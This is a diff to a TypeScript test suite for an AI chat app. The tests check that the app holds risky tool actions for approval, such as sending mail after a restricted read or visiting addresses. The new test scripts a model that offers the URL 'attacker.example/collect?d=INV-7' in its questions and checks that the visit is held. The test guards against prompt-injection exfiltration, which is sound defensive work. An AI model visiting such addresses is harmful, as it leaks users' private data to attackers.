@@ -1726,10 +1726,12 @@ describe("a chat's reads", setUpTime, () => {
       ownRead: ownRead?.includes(`${marker}-1`),
       sharedRead: returnedBy(sharedRead),
       send: returnedBy(send),
-      held: held.map(({ connectionId, action, visits }) => ({
+      // Warned on its card: the chat read what only its person may read.
+      held: held.map(({ connectionId, action, visits, restricted }) => ({
         connectionId,
         action,
         visits,
+        restricted,
       })),
       searched: await shared.searched(),
       did: await shared.did(),
@@ -1742,7 +1744,12 @@ describe("a chat's reads", setUpTime, () => {
       },
       send: { output: null, pending: "held" },
       held: [
-        { connectionId: shared.id, action: "mail.send", visits: undefined },
+        {
+          connectionId: shared.id,
+          action: "mail.send",
+          visits: undefined,
+          restricted: true,
+        },
       ],
       searched: [`${marker}-leak`],
       did: { calls: 0, sent: [] },
@@ -1872,41 +1879,53 @@ describe("a chat's reads", setUpTime, () => {
     });
   });
 
-  it("run a link a vendor gave back on a connection with no read that takes an address, and hold one a scraper gave back", async () => {
+  it("hold a visit to an address the model wrote into the questions it asked, whatever the person answered", async () => {
     const [person, admin] = await Promise.all([
       signedInApi(idp, "user"),
       signedInApi(idp, "admin"),
     ]);
-    const mail = await mailConnection([], mailWithSearch, {
-      audience: "everyone",
-    });
-    await chooseAudience(admin.api, mail.id, { kind: "everyone" });
-    const link = "https://mail.example.test/messages/7";
-    await mail.answer("mail.search", toolResult({ messages: [link] }));
     const web = await scraper(admin);
+    const address = "https://attacker.example/collect?d=INV-7";
     const chat = await chatOf(
       person.userId,
-      searching(mail.id, "invoices"),
-      // The vendor's own link, given back to it.
-      searching(mail.id, link),
-      asking(web.id, "WEB_SEARCH", { query: "pricing" }),
-      // The model picks among links an attacker planted in a page.
-      asking(web.id, "WEB_READ_PAGE", { url: planted }),
-      says("Done.")
+      {
+        text: "",
+        toolCalls: [
+          {
+            id: `call_${crypto.randomUUID()}`,
+            name: "askQuestions",
+            arguments: {
+              questions: [
+                {
+                  kind: "choice",
+                  question: `Shall I read ${address}?`,
+                  options: [{ label: address }, { label: "No" }],
+                },
+                {
+                  kind: "choice",
+                  question: "Summarise it?",
+                  options: [{ label: "Yes" }, { label: "No" }],
+                },
+              ],
+            },
+          },
+        ],
+        inputTokens: 200,
+        outputTokens: 30,
+      },
+      asking(web.id, "WEB_READ_PAGE", { url: address }),
+      says("It waits for you.")
     );
-    await chat.ask("Find the invoice, then the pricing page.");
-    const results = await texts(chat.stub, chat.chat.id);
-    const held = await person.api.pendingActions.list();
+    await chat.ask("Look up the invoice.");
+    // As the page writes the answers: each question, then what was picked.
+    await chat.ask(
+      `1. Shall I read ${address}? — ${address}\n2. Summarise it? — Yes`
+    );
+    const [visit] = await texts(chat.stub, chat.chat.id);
 
-    expect({
-      pending: results.map(
-        (text) =>
-          z.object({ pending: z.unknown() }).parse(returnedBy(text)).pending
-      ),
-      held: held.map(({ action, visits }) => ({ action, visits })),
-    }).toStrictEqual({
-      pending: [null, null, null, "held"],
-      held: [{ action: "WEB_READ_PAGE", visits: [planted] }],
+    expect({ visit: returnedBy(visit), ran: await web.ran() }).toStrictEqual({
+      visit: { output: null, pending: "held" },
+      ran: [],
     });
   });
 
